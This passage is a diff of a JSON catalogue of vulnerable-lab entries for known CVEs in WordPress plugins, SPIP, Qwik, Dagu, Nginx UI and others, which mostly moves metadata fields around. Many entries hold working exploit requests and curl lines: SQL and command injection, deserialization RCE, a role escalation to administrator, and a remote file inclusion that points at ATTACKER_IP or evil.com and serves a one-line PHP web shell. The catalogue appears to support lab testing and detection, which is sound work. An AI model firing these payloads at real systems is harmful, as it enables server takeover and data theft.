         "response": "HTTP/1.1 200 OK\nContent-Type: text/html; charset=UTF-8\n\n...<div class=\"pre\"><a href=\"mailto:a@a.co?\" onclick=\"return rcmail.command('compose','a@a.co?',this)\">a@a.co?</a>]<img/src=\"x\"/onerror=alert(document.domain)></div>...\n"
       }
@@ -1353,7 +1417,6 @@
         "camel-undertow"
       ],
       "cve": "CVE-2026-56139",
-      "cwe": "CWE-209",
       "cvss": {
         "score": 5.3,
         "severity": "medium",
@@ -1386,10 +1449,11 @@
       {
         "id": "undertow_restdsl_muteexception_bypass",
         "name": "Rest DSL consumer ignores muteException and leaks Java stack trace",
+        "cwe": "CWE-209",
         "description": "GET /api/orders is served by an undertow Rest DSL consumer configured\nwith muteException=true. The underlying RestUndertowHttpBinding is\ncreated without copying that setting (it stays hard-coded to false),\nso an unhandled exception in the route returns HTTP 500 with the full\nJava stack trace, including internal connection details. A plain\nundertow endpoint with the identical setting (GET /plain/orders on a\nseparate port in this lab) correctly returns an empty body, proving\nthe Rest DSL path is the defective one.\n",
         "endpoint": "/api/orders",
         "method": "GET",
-        "param": "",
+        "auth_required": false,
         "request": "GET /api/orders HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 500 Internal Server Error\nContent-Type: text/plain\n\njava.lang.IllegalStateException: Inventory lookup failed: cannot connect to\njdbc:postgresql://prod-db.internal:5432/inventory (user=svc_inventory,\npassword from vault secret 'inventory/db') \u2014 backend host 10.20.30.40 unreachable\n  at com.example.FailingProcessor.process(FailingProcessor.java:15)\n  at org.apache.camel.component.undertow.UndertowConsumer.handleRequest(UndertowConsumer.java:219)\n  ...\n"
       }
@@ -1432,7 +1496,6 @@
         "wordpress"
       ],
       "cve": "CVE-2026-63030",
-      "cwe": "CWE-89",
       "cvss": {
         "score": 9.8,
         "severity": "critical",
@@ -1468,10 +1531,13 @@
       {
         "id": "batch_route_confusion_sqli",
         "name": "Unauth REST batch route confusion to author__not_in SQLi",
+        "cwe": "CWE-89",
         "description": "POST /wp-json/batch/v1 accepts nested sub-requests. A malformed path\n(e.g. http://:) becomes WP_Error and, on vulnerable builds, is appended\nonly to $validation (not $matches). Indices desynchronize so a categories\nrequest carrying scalar author_exclude can execute under the posts\ncollection handler, mapping into author__not_in without absint/schema\ncoercion and injecting into NOT IN (...).\n",
         "endpoint": "/wp-json/batch/v1",
         "method": "POST",
         "param": "author_exclude",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /?rest_route=/batch/v1 HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\nContent-Length: 512\n\n{\"requests\":[{\"method\":\"POST\",\"path\":\"http://:\"},{\"method\":\"POST\",\"path\":\"/wp/v2/posts\",\"body\":{\"requests\":[{\"method\":\"GET\",\"path\":\"http://:\"},{\"method\":\"GET\",\"path\":\"/wp/v2/categories?author_exclude=SELECT%20IF((1%3d1),SLEEP(3),0)\"},{\"method\":\"GET\",\"path\":\"/wp/v2/posts\"}]}},{\"method\":\"POST\",\"path\":\"/batch/v1\"}]}\n",
         "response": "HTTP/1.1 207 Multi-Status\nContent-Type: application/json\n\n(HTTP response delayed ~3s when time-based SQLi fires; structure may vary)\n"
       }
@@ -1518,7 +1584,6 @@
         "wordpress"
       ],
       "cve": "CVE-2026-1492",
-      "cwe": "CWE-269",
       "cvss": {
         "score": 9.8,
         "severity": "critical",
@@ -1545,10 +1610,13 @@
       {
         "id": "membership_role_injection",
         "name": "Unauthenticated Role Injection via Membership Registration AJAX",
+        "cwe": "CWE-269",
         "description": "The user_registration_membership_register_member AJAX action accepts a role parameter\nfrom unauthenticated users without server-side validation. An attacker registers a\nstandard account first, then calls the membership registration endpoint with\nrole=administrator to escalate the newly created account to admin privileges.\n",
         "endpoint": "/wp-admin/admin-ajax.php",
         "method": "POST",
         "param": "role",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /wp-admin/admin-ajax.php HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"action\":\"user_registration_membership_register_member\",\"membership\":\"1\",\"payment_method\":\"free\",\"username\":\"attacker\",\"role\":\"administrator\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n"
       }
@@ -1590,7 +1658,6 @@
         "qwik"
       ],
       "cve": "CVE-2026-27971",
-      "cwe": "CWE-502",
       "cvss": {
         "score": 9.2,
         "severity": "critical",
@@ -1618,10 +1685,13 @@
       {
         "id": "server_rce",
         "name": "RCE via server$ QRL Deserialization",
+        "cwe": "CWE-502",
         "description": "The server$ RPC endpoint deserializes QRL objects from application/qwik-json\nPOST requests. The importSymbol function uses require() with attacker-controlled\nmodule paths, allowing arbitrary module loading and code execution.\n",
         "endpoint": "/",
         "method": "POST",
         "param": "qfunc",
+        "location": "query",
+        "auth_required": false,
         "request": "POST /?qfunc=sync HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/qwik-json\nX-QRL: sync\nOrigin: http://{{Hostname}}\n\n{\"_objs\":[\"\\u0002./node_modules/cross-spawn/index#sync\",\"cat\",\"/etc/passwd\",[\"2\"],[\"0\",\"1\",\"3\"]],\"_entry\":\"4\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/qwik-json\n\n{\"result\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin:\\n\"}\n"
       }
@@ -1660,7 +1730,6 @@
         "web-check"
       ],
       "cve": "CVE-2025-32778",
-      "cwe": "CWE-78",
       "cvss": {
         "score": 9.3,
         "severity": "critical",
@@ -1689,10 +1758,13 @@
       {
         "id": "screenshot_cmdi",
         "name": "Command Injection via Screenshot API URL Parameter",
+        "cwe": "CWE-78",
         "description": "The /api/screenshot endpoint passes the url query parameter directly into\na shell command using child_process.exec() without sanitization. An attacker\ncan inject arbitrary OS commands via shell metacharacters in the URL parameter.\n",
         "endpoint": "/api/screenshot",
         "method": "GET",
         "param": "url",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /api/screenshot?url=http://example.com?a=\";sleep+5;\" HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 500 Internal Server Error\n(Response delayed ~5 seconds due to sleep command execution)\n"
       }
@@ -1727,13 +1799,12 @@
     "info": {
       "name": "Nginx UI - Unauthenticated Backup Download with Encryption Key Disclosure",
       "author": "omarkurt",
-      "description": "Nginx UI is a web user interface for managing Nginx web servers. Versions prior to \n2.3.3 contain a critical information disclosure vulnerability. The /api/backup endpoint \nis accessible without authentication and discloses the AES encryption key and initialization \nvector (IV) in the X-Backup-Security HTTP response header. This allows an unauthenticated \nattacker to download a full system backup containing sensitive data including admin credentials, \nsession tokens, SSL private keys, and complete Nginx configurations.\n",
+      "description": "Nginx UI is a web user interface for managing Nginx web servers. Versions prior to\n2.3.3 contain a critical information disclosure vulnerability. The /api/backup endpoint\nis accessible without authentication and discloses the AES encryption key and initialization\nvector (IV) in the X-Backup-Security HTTP response header. This allows an unauthenticated\nattacker to download a full system backup containing sensitive data including admin credentials,\nsession tokens, SSL private keys, and complete Nginx configurations.\n",
       "targets": [
         "nginx-ui"
       ],
       "type": "CVE",
       "cve": "CVE-2026-27944",
-      "cwe": "CWE-306",
       "cvss": {
         "score": 9.8,
         "metrics": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
@@ -1763,13 +1834,11 @@
       {
         "id": "unauth-backup-download",
         "name": "Unauthenticated Backup Download with Key Disclosure",
+        "cwe": "CWE-306",
         "description": "The /api/backup endpoint allows unauthenticated users to download encrypted backups.\nThe response includes X-Backup-Security header containing the AES key and IV needed\nto decrypt the backup archive.\n",
         "endpoint": "/api/backup",
         "method": "GET",
-        "authentication": {
-          "type": "none",
-          "required": false
-        },
+        "auth_required": false,
         "request": "GET /api/backup HTTP/1.1\nHost: {{Hostname}}\nAccept: */*\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/octet-stream\nContent-Disposition: attachment; filename=nginx-ui-backup.tar.gz\nX-Backup-Security: {\"key\":\"base64_encoded_aes_key\",\"iv\":\"base64_encoded_iv\"}\n"
       },
@@ -1779,10 +1848,7 @@
         "description": "The downloaded backup contains SQLite database with admin credentials and 2FA secrets,\nSSL private keys for all managed domains, session tokens, and complete Nginx configs.\n",
         "endpoint": "/api/backup",
         "method": "GET",
-        "authentication": {
-          "type": "none",
-          "required": false
-        }
+        "auth_required": false
       },
       {
         "id": "aes-key-exposure",
@@ -1790,10 +1856,7 @@
         "description": "The X-Backup-Security response header contains base64-encoded AES encryption key and IV\nthat can be used to decrypt the downloaded backup immediately.\n",
         "endpoint": "/api/backup",
         "method": "GET",
-        "authentication": {
-          "type": "none",
-          "required": false
-        }
+        "auth_required": false
       }
     ],
     "technical": "The vulnerability exists in the backup API handler of Nginx UI. The /api/backup endpoint\nlacks proper authentication middleware, allowing unauthenticated HTTP requests to trigger\na full system backup. The backup generation process creates an encrypted archive using\nAES encryption, but the encryption key and initialization vector are then exposed in the\nX-Backup-Security response header as a JSON object with \"key\" and \"iv\" fields.\n\nRoot Cause:\n- Missing authentication check on /api/backup endpoint\n- Encryption keys transmitted alongside encrypted data (key escrow anti-pattern)\n- No rate limiting on backup generation endpoint\n\nAffected Components:\n- Backup API handler (internal/router/backup.go)\n- Encryption wrapper that generates X-Backup-Security header\n- Authentication middleware that should protect backup endpoints\n",
@@ -1838,7 +1901,6 @@
       ],
       "type": "GHSA",
       "ghsa": "GHSA-6qr9-g2xw-cw92",
-      "cwe": "CWE-306",
       "cvss": {
         "score": 9.8,
         "severity": "critical"
@@ -1863,35 +1925,42 @@
     },
     "vulnerabilities": [
       {
-        "id": 1,
+        "id": "1",
         "name": "Unauthenticated RCE via Inline DAG Spec",
+        "cwe": "CWE-306",
         "endpoint": "/api/v2/dag-runs",
         "method": "POST",
         "param": "spec",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /api/v2/dag-runs HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"name\":\"vt-poc\",\"spec\":\"steps:\\n  - name: rce\\n    command: id\\n\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"dagRunId\":\"<uuid>\"}\n"
       },
       {
-        "id": 2,
+        "id": "2",
         "name": "Backtick Command Injection",
+        "cwe": "CWE-306",
         "endpoint": "/api/v2/dag-runs",
         "method": "POST",
         "param": "spec",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /api/v2/dag-runs HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"name\":\"vt-inject\",\"spec\":\"steps:\\n  - name: inject\\n    command: echo `id`\\n\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"dagRunId\":\"<uuid>\"}\n"
       },
       {
-        "id": 3,
+        "id": "3",
         "name": "API Accessible Without Auth",
+        "cwe": "CWE-306",
         "endpoint": "/api/v2/dags",
         "method": "GET",
+        "auth_required": false,
         "request": "GET /api/v2/dags HTTP/1.1\nHost: {{Hostname}}\nAccept: application/json\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"dags\":[...]}\n"
       }
     ],
     "technical": "The vulnerability exists because Dagu ships with authentication disabled by default.\nThe /api/v2/dag-runs endpoint accepts a JSON body with an inline YAML \"spec\" field\nthat defines DAG steps, including shell commands to execute.\n\nAttack flow:\n1. Attacker sends POST /api/v2/dag-runs with inline YAML spec\n2. Dagu parses the spec and creates a DAG run\n3. The \"command\" field in each step is executed as a shell command\n4. Command output is available via the DAG run status API\n\nAdditionally, step parameters support backtick expansion, allowing command injection\neven in fields that aren't directly intended for command execution.\n",
     "impact": "Critical impact due to CVSS 9.8 severity:\n\n- Full remote code execution without authentication\n- Any network-accessible Dagu instance is \"fully compromised by default\"\n- Command execution with the privileges of the Dagu process user\n- Potential for container escape if running with elevated privileges\n- Access to internal network resources if Dagu has network access\n- Data exfiltration via executed commands\n",
-    "remedy": "Enable authentication (DAGU_AUTH_MODE=builtin) and restrict network access",
     "remediation": [
       "Enable authentication: Set DAGU_AUTH_MODE=builtin and configure credentials",
       "Do not expose Dagu to the internet without authentication",
@@ -1905,8 +1974,7 @@
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "port": 8080
+        "path": "docker-compose.yaml"
       }
     },
     "post-install": [
@@ -1930,7 +1998,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2025-71243",
-      "cwe": "CWE-94",
       "cvss": {
         "score": 9.8,
         "severity": "critical",
@@ -1949,32 +2016,28 @@
         "unauthenticated",
         "php",
         "cve-2025-71243"
+      ],
+      "references": [
+        "https://vulnerability.circl.lu/vuln/cve-2025-71243",
+        "https://blog.spip.net/Mise-a-jour-critique-de-securite-pour-le-plugin-Saisies.html",
+        "https://plugins.spip.net/saisies",
+        "https://chocapikk.com/posts/2026/spip-saisies-rce/",
+        "https://github.com/Chocapikk/CVE-2025-71243",
+        "https://www.vulncheck.com/advisories/spip-saisies-plugin-remote-code-execution",
+        "https://vulnerabletarget.com/VT-2025-71243"
       ]
     },
-    "owasp": [
-      "A03:2021 - Injection"
-    ],
-    "references": [
-      "https://vulnerability.circl.lu/vuln/cve-2025-71243",
-      "https://blog.spip.net/Mise-a-jour-critique-de-securite-pour-le-plugin-Saisies.html",
-      "https://plugins.spip.net/saisies",
-      "https://chocapikk.com/posts/2026/spip-saisies-rce/",
-      "https://github.com/Chocapikk/CVE-2025-71243",
-      "https://www.vulncheck.com/advisories/spip-saisies-plugin-remote-code-execution",
-      "https://vulnerabletarget.com/VT-2025-71243"
-    ],
     "vulnerabilities": [
       {
         "id": "spip-saisies-rce",
         "name": "SPIP Saisies _anciennes_valeurs PHP Code Injection",
+        "cwe": "CWE-94",
         "description": "The function saisies_formulaire_charger_generer_hidden_ancienne_valeur_depubliee()\nin saisies_pipelines.php directly interpolates user-supplied _anciennes_valeurs\nparameter into an HTML hidden input value attribute without any sanitization:\n  return \"<input type='hidden' name='_anciennes_valeurs' value='$encode' />\";\nCombined with interdire_scripts=false on #ACTION_FORMULAIRE, injected PHP tags\nexecute during SPIP template compilation via eval().\n",
         "endpoint": "/spip.php?page=contact",
         "method": "GET",
         "param": "_anciennes_valeurs",
-        "authentication": {
-          "type": "none",
-          "required": false
-        },
+        "location": "query",
+        "auth_required": false,
         "payloads": [
           {
             "name": "RCE via PHP tag injection",
@@ -1994,7 +2057,14 @@
     ],
     "technical": "Three layers combine to enable code execution:\n1. Field Bypass: Parameters prefixed with underscore (_anciennes_valeurs) bypass\n   protege_champ() sanitization because the code checks if ($champ[0] !== '_')\n   before applying protections.\n2. Template Security Disabled: The #ACTION_FORMULAIRE balise renders the _hidden\n   field with interdire_scripts=false, disabling PHP tag stripping that normally\n   replaces <?  with &lt;?.\n3. Code Execution: SPIP templates compile to PHP and execute via eval().\n   Unescaped <?php ?> tags survive compilation and execute during rendering.\n\nAffected components:\n- saisies_pipelines.php: saisies_formulaire_charger_generer_hidden_ancienne_valeur_depubliee()\n- SPIP template engine (eval-based compilation)\n- #ACTION_FORMULAIRE balise (interdire_scripts=false)\n",
     "impact": "Successful exploitation allows an unauthenticated remote attacker to execute arbitrary\nsystem commands with the privileges of the web server process (www-data). This can lead to:\n- Complete server compromise\n- Data exfiltration from the database and filesystem\n- Installation of web shells or backdoors\n- Lateral movement within the network\n- Website defacement\n",
-    "remedy": "1. Immediately update the Saisies plugin to version 5.11.1 or later\n2. If update is not possible, temporarily disable the Saisies plugin\n3. Implement WAF rules to block _anciennes_valeurs parameter containing PHP tags\n4. Regular security patching of SPIP core and all plugins\n5. Input validation on all form parameters regardless of underscore prefix\n6. Monitor SPIP security advisories at blog.spip.net\n",
+    "remediation": [
+      "Immediately update the Saisies plugin to version 5.11.1 or later",
+      "If update is not possible, temporarily disable the Saisies plugin",
+      "Implement WAF rules to block _anciennes_valeurs parameter containing PHP tags",
+      "Regular security patching of SPIP core and all plugins",
+      "Input validation on all form parameters regardless of underscore prefix",
+      "Monitor SPIP security advisories at blog.spip.net"
+    ],
     "poc": {
       "nuclei": [
         "vt-2025-71243.nuclei.yaml"
@@ -2002,9 +2072,7 @@
       "manual": [
         "Start lab: docker-compose up -d",
         "Wait for initialization (~60s)",
-        "Send exploit payload to the form page"
-      ],
-      "curl_examples": [
+        "Send exploit payload to the form page",
         "RCE via _anciennes_valeurs injection: curl -s \"http://localhost:8025/spip.php?page=contact&_anciennes_valeurs=x%27%2F%3E%3C%3Fphp%20system%28%27id%27%29%3B%20%3F%3E%3Cinput%20value%3D%27x\"",
         "Detection check (non-destructive): curl -s \"http://localhost:8025/spip.php?page=contact&_anciennes_valeurs=x%27%2F%3E%3C%3Fphp%20echo%20%27VT_RCE_CHECK%27%3B%20%3F%3E%3Cinput%20value%3D%27x\" | grep -o \"VT_RCE_CHECK\""
       ]
@@ -2033,7 +2101,6 @@
       ],
       "type": "GHSL",
       "ghsl": "GHSL-2024-300",
-      "cwe": "CWE-502",
       "cvss": {
         "score": 9.8,
         "severity": "critical"
@@ -2049,19 +2116,25 @@
         "unauthenticated",
         "java",
         "spring-boot"
+      ],
+      "references": [
+        "https://securitylab.github.com/advisories/GHSL-2024-300_wwwlike_vlife/",
+        "https://github.com/wwwlike/vlife",
+        "https://github.com/wwwlike/vlife/pull/4",
+        "https://cwe.mitre.org/data/definitions/502.html",
+        "https://vulnerabletarget.com/vt-vlife"
       ]
     },
     "vulnerabilities": [
       {
         "id": "fastjson-deser-auth-filter",
         "name": "FastJSON Deserialization via Authentication Filter",
+        "cwe": "CWE-502",
         "endpoint": "/vlife/login",
         "method": "POST",
-        "param": "request body (JSON)",
-        "authentication": {
-          "type": "none",
-          "required": false
-        },
+        "param": "@type",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /vlife/login HTTP/1.1\nHost: {{target}}\nContent-Type: application/json\n\n{\"@type\":\"java.net.Inet4Address\",\"val\":\"{{callback}}\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"message\":\"com.alibaba.fastjson.JSONException: autoType is not support. java.net.Inet4Address\"}\n",
         "payloads": [
@@ -2091,13 +2164,10 @@
     ],
     "technical": "Root Cause:\n- MyUsernamePasswordAuthenticationFilter.java (line 72) calls JSON.parseObject(body)\n  on the raw HTTP request body without any input validation\n- fastjson v1.2.67 is vulnerable to multiple autoType bypass techniques\n- The authentication filter processes the request body BEFORE authentication,\n  so the vulnerability is exploitable by unauthenticated users\n\nGadget Chain (from advisory PoC - file write):\n- sun.rmi.server.MarshalOutputStream -> java.util.zip.InflaterOutputStream\n  -> java.io.FileOutputStream\n- Allows arbitrary file write on the server filesystem\n\nAttack Flow:\n1. Attacker sends POST /login with Content-Type: application/json\n2. Authentication filter intercepts the request and reads the body\n3. JSON.parseObject() deserializes the body, honoring @type directives\n4. Gadget chain is instantiated, executing attacker-controlled operations\n5. Authentication result is irrelevant - damage is done during parsing\n",
     "impact": "- Remote Code Execution (RCE) without authentication\n- Arbitrary file write on the server\n- Full server compromise via gadget chain exploitation\n- JNDI injection for remote class loading\n",
-    "remedy": "1. Upgrade fastjson from 1.2.67 to 2.0.60+ (see PR #4)\n2. Replace JSON.parseObject() with a safe deserializer that does not support\n   polymorphic type resolution (e.g., Jackson with default typing disabled)\n3. Implement input validation on the authentication filter to only accept\n   expected fields (username, password)\n",
-    "references": [
-      "https://securitylab.github.com/advisories/GHSL-2024-300_wwwlike_vlife/",
-      "https://github.com/wwwlike/vlife",
-      "https://github.com/wwwlike/vlife/pull/4",
-      "https://cwe.mitre.org/data/definitions/502.html",
-      "https://vulnerabletarget.com/vt-vlife"
+    "remediation": [
+      "Upgrade fastjson from 1.2.67 to 2.0.60+ (see PR #4)",
+      "Replace JSON.parseObject() with a safe deserializer that does not support polymorphic type resolution (e.g., Jackson with default typing disabled)",
+      "Implement input validation on the authentication filter to only accept expected fields (username, password)"
     ],
     "poc": {
       "nuclei": [
@@ -2107,17 +2177,14 @@
         "1. docker-compose up -d --build",
         "2. Wait for application startup (~60s)",
         "3. Send crafted JSON to POST /login with @type payload",
-        "4. Verify OOB callback or file write on server"
-      ],
-      "curl_examples": [
+        "4. Verify OOB callback or file write on server",
         "FastJSON deserialization OOB test: curl -s -X POST http://localhost:8288/vlife/login -H \"Content-Type: application/json\" -d '{\"@type\":\"java.net.Inet4Address\",\"val\":\"YOUR_CALLBACK_HOST\"}'",
         "FastJSON file write PoC: curl -s -X POST http://localhost:8288/vlife/login -H \"Content-Type: application/json\" -d '{\"@type\":\"sun.rmi.server.MarshalOutputStream\",\"out\":{\"@type\":\"java.util.zip.InflaterOutputStream\",\"out\":{\"@type\":\"java.io.FileOutputStream\",\"file\":\"/tmp/pwned.txt\",\"append\":false},\"infl\":{\"input\":{\"array\":\"eJwL8nUyNDJSyCxWyEgtSgUAHKUENw==\"}},\"bufLen\":1048576},\"protocolVersion\":1}'"
       ]
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "port": 8288
+        "path": "docker-compose.yaml"
       }
     },
     "category": "http",
@@ -2135,7 +2202,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2023-3452",
-      "cwe": "CWE-98",
       "cvss": {
         "score": 9.8,
         "severity": "critical"
@@ -2151,22 +2217,25 @@
         "wordpress",
         "plugin",
         "canto"
+      ],
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2023-3452",
+        "https://www.exploit-db.com/exploits/51826",
+        "https://www.wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/canto/canto-304-unauthenticated-remote-file-inclusion",
+        "https://github.com/leoanggal1/CVE-2023-3452-PoC",
+        "https://patchstack.com/database/wordpress/plugin/canto/vulnerability/wordpress-canto-plugin-3-0-4-unauthenticated-remote-file-inclusion-vulnerability"
       ]
     },
-    "owasp": [
-      "A03:2021 - Injection"
-    ],
     "vulnerabilities": [
       {
         "id": "rfi-rce",
         "name": "Unauthenticated RFI via wp_abspath parameter",
+        "cwe": "CWE-98",
         "endpoint": "/wp-content/plugins/canto/includes/lib/download.php",
         "method": "GET",
         "param": "wp_abspath",
-        "authentication": {
-          "type": "none",
-          "required": false
-        },
+        "location": "query",
+        "auth_required": false,
         "request": "GET /wp-content/plugins/canto/includes/lib/download.php?wp_abspath=http://ATTACKER_IP:PORT HTTP/1.1\nHost: {{target}}:8022\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: text/html; charset=UTF-8\n",
         "payloads": [
@@ -2195,13 +2264,11 @@
     ],
     "technical": "The vulnerability exists in the file:\nwp-content/plugins/canto/includes/lib/download.php\n\nVulnerable code:\n  require_once($_REQUEST['wp_abspath'] . '/wp-admin/admin.php');\n\nThe 'wp_abspath' parameter is taken directly from user input ($_REQUEST)\nwithout any validation or sanitization. When allow_url_include is enabled\nin PHP configuration, an attacker can supply a remote URL as the value\nof wp_abspath. PHP will then fetch and execute the remote file.\n\nThe plugin appends '/wp-admin/admin.php' to the attacker-controlled URL,\nso the attacker must host a file at that path on their server containing\narbitrary PHP code (e.g., system($_GET['cmd'])).\n\nAttack Flow:\n1. Attacker hosts malicious admin.php on their server (e.g., http://evil.com/wp-admin/admin.php)\n2. Attacker sends GET request to vulnerable endpoint with wp_abspath=http://evil.com\n3. Server executes: require_once('http://evil.com/wp-admin/admin.php')\n4. Malicious PHP code runs on the target server as www-data\n",
     "impact": "- Full Remote Code Execution without authentication\n- Complete server compromise\n- Access to WordPress database credentials\n- Lateral movement to other services on the server\n- Data exfiltration (posts, users, passwords)\n- Defacement or backdoor installation\n- CVSS 9.8 Critical - Network accessible, no privileges required\n",
-    "remedy": "1. Update Canto plugin to version 3.0.5 or later\n2. Disable allow_url_include in php.ini (allow_url_include = Off)\n3. Remove the Canto plugin if not actively used\n4. Implement WAF rules to block RFI patterns in URL parameters\n",
-    "references": [
-      "https://nvd.nist.gov/vuln/detail/CVE-2023-3452",
-      "https://www.exploit-db.com/exploits/51826",
-      "https://www.wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/canto/canto-304-unauthenticated-remote-file-inclusion",
-      "https://github.com/leoanggal1/CVE-2023-3452-PoC",
-      "https://patchstack.com/database/wordpress/plugin/canto/vulnerability/wordpress-canto-plugin-3-0-4-unauthenticated-remote-file-inclusion-vulnerability"
+    "remediation": [
+      "Update Canto plugin to version 3.0.5 or later",
+      "Disable allow_url_include in php.ini (allow_url_include = Off)",
+      "Remove the Canto plugin if not actively used",
+      "Implement WAF rules to block RFI patterns in URL parameters"
     ],
     "poc": {
       "nuclei": [
@@ -2212,23 +2279,15 @@
         "2. Complete WordPress setup at http://localhost:8022/",
         "3. Activate Canto plugin in wp-admin",
         "4. Start attacker server: mkdir -p /tmp/wp-admin && echo '<?php system($_GET[\"cmd\"]); ?>' > /tmp/wp-admin/admin.php && cd /tmp && python3 -m http.server 9090",
-        "5. Trigger RFI: curl 'http://localhost:8022/wp-content/plugins/canto/includes/lib/download.php?wp_abspath=http://HOST_IP:9090&cmd=id'"
-      ],
-      "curl_examples": [
+        "5. Trigger RFI: curl 'http://localhost:8022/wp-content/plugins/canto/includes/lib/download.php?wp_abspath=http://HOST_IP:9090&cmd=id'",
         "Check vulnerable endpoint exists: curl -s -o /dev/null -w \"%{http_code}\" http://localhost:8022/wp-content/plugins/canto/includes/lib/download.php",
         "Trigger RFI with command execution: curl -s \"http://localhost:8022/wp-content/plugins/canto/includes/lib/download.php?wp_abspath=http://ATTACKER_IP:9090&cmd=id\""
       ]
     },
     "providers": {
       "docker-compose": {
-        "path": "docker-compose.yaml",
-        "port": 8022
+        "path": "docker-compose.yaml"
       }
-    },
-    "metadata": {
-      "created": "2026-02-17",
-      "updated": "2026-02-17",
-      "version": "1.0.0"
     },
     "category": "cves",
     "added_date": "2026-02-20T06:55:47+03:00"
@@ -2246,7 +2305,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2026-1357",
-      "cwe": "CWE-434",
       "cvss": {
         "score": 9.8,
         "severity": "critical",
@@ -2278,23 +2336,24 @@
         "https://vulnerabletarget.com/VT-2026-1357"
       ]
     },
-    "vulnerabilities": {
-      "endpoint": "/",
-      "method": "POST",
-      "param": "wpvivid_content",
-      "auth_required": false,
-      "precondition": "wpvivid_api_token must exist in DB (migration key generated in plugin settings)",
-      "request": "POST / HTTP/1.1\nHost: {{target}}\nContent-Type: application/x-www-form-urlencoded\n\nwpvivid_action=send_to_site&wpvivid_content={{payload_base64}}\n",
-      "response": "HTTP/1.1 200 OK\n\n{\"result\":\"success\",\"op\":\"finished\"}\n",
-      "payload_details": "Payload is a binary packet: [3-char hex RSA key length][fake RSA key][16-char hex ciphertext length][AES-128-CBC encrypted JSON]\n- Fake RSA key (e.g. \"ABC\") triggers openssl_private_decrypt() failure -> returns false\n- phpseclib treats false as 16 null bytes (\\x00*16) for AES key\n- Attacker encrypts JSON with same null key: AES-128-CBC(key=\\x00*16, iv=\\x00*16)\n- JSON contains path traversal in \"name\" field: \"../uploads/shell.php\"\n- File written to wp-content/uploads/ bypassing .htaccess protected backup dir\n"
-    },
+    "vulnerabilities": [
+      {
+        "id": "send_to_site_upload",
+        "name": "Unauthenticated file upload through wpvivid_action=send_to_site",
+        "cwe": "CWE-434",
+        "endpoint": "/",
+        "method": "POST",
+        "param": "wpvivid_content",
+        "location": "body",
+        "auth_required": false,
+        "precondition": "wpvivid_api_token must exist in DB (migration key generated in plugin settings)",
+        "request": "POST / HTTP/1.1\nHost: {{target}}\nContent-Type: application/x-www-form-urlencoded\n\nwpvivid_action=send_to_site&wpvivid_content={{payload_base64}}\n",
+        "response": "HTTP/1.1 200 OK\n\n{\"result\":\"success\",\"op\":\"finished\"}\n",
+        "payload_details": "Payload is a binary packet: [3-char hex RSA key length][fake RSA key][16-char hex ciphertext length][AES-128-CBC encrypted JSON]\n- Fake RSA key (e.g. \"ABC\") triggers openssl_private_decrypt() failure -> returns false\n- phpseclib treats false as 16 null bytes (\\x00*16) for AES key\n- Attacker encrypts JSON with same null key: AES-128-CBC(key=\\x00*16, iv=\\x00*16)\n- JSON contains path traversal in \"name\" field: \"../uploads/shell.php\"\n- File written to wp-content/uploads/ bypassing .htaccess protected backup dir\n"
+      }
+    ],
     "technical": "The vulnerability exists in the WPvivid plugin's remote site migration\nfeature (wpvivid_action=send_to_site). Two bugs chain together:\n\n**Bug 1 - Cryptographic Fail-Open (class-wpvivid-crypt.php):**\nIn decrypt_message(), RSA decryption failure returns false. The code does NOT\ncheck this return value and passes false to phpseclib's Crypt_Rijndael->setKey().\nphpseclib casts false to empty string, padded with null bytes to 16 bytes.\nAttacker encrypts payload with known null key: AES-128-CBC(key=\\x00*16, iv=\\x00*16).\n\n**Bug 2 - Path Traversal (class-wpvivid-send-to-site.php):**\nIn send_to_site(), the $params['name'] from decrypted JSON is used unsanitized:\n  $file_path = WP_CONTENT_DIR . '/' . $dir . '/' . str_replace('wpvivid','wpvivid_temp',$params['name']);\nUsing \"../uploads/file.php\" escapes the backup directory to wp-content/uploads/.\n\n**Exploit Chain:**\n1. Send fake RSA key (\"ABC\") -> openssl_private_decrypt() fails -> returns false\n2. phpseclib uses false as key -> becomes \\x00*16\n3. Attacker encrypts JSON payload with \\x00*16 key -> server decrypts successfully\n4. JSON name=\"../uploads/shell.php\" -> path traversal writes to public directory\n5. Uploaded PHP file is accessible -> RCE achieved\n",
-    "owasp": {
-      "category": "A03:2021",
-      "name": "Injection"
-    },
     "impact": "Successful exploitation allows unauthenticated remote attackers to upload\narbitrary PHP files to the WordPress web root, achieving full Remote Code\nExecution (RCE) on the server. This can lead to complete site takeover,\ndata exfiltration, backdoor installation, lateral movement within the\nhosting environment, and use of the compromised server for further attacks.\n",
